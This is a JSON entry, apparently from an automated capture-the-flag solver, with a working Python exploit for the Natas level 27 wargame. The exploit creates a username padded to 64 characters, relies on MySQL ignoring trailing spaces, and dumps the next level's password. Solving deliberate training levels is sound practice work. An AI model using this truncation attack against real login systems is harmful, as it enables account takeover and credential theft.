@@ -1,0 +1,7 @@
+{
+  "id": "natas-truncation-exec",
+  "title": "Natas27：varchar(64) 用户名截断 + MySQL 忽略尾随空格，dumpData(trim) 泄露 natas28",
+  "purpose": "natas27 创建用户用 substr(0,64)，MySQL 忽略尾随空格比较；造 natas28+57空格 用户后登录触发 dumpData(trim) 返回 natas28 行口令。",
+  "code": "# NATAS_TRUNCATION_EXEC: varchar(64) 截断 + MySQL 忽略尾随空格，dumpData(trim) 泄露 natas28\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nTARGET = \"__TARGET__\"   # natas{level+1}\n\nsession = requests.Session(); session.trust_env = False\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\nurl = BASE + \"index.php\"\npw = \"x\"\npad = TARGET + (\" \" * 57)          # 64 位（natas28 + 57 空格）\ncreate_user = pad + \"x\"            # 长度>64：createUser substr(0,64) 存成 natas28+57空格\n\nsession.post(url, data={\"username\": create_user, \"password\": pw}, timeout=15)\nresp = session.post(url, data={\"username\": pad, \"password\": pw}, timeout=15)  # 尾随空格触发 dumpData(trim->natas28)\npws = [p for p in re.findall(r\"[A-Za-z0-9]{32}\", resp.text) if p != PASSWORD]\nprint(\"RESULT:\", pws, flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas27 模式、源码含 varchar(64)/substr/trim 时执行一次。"
+}
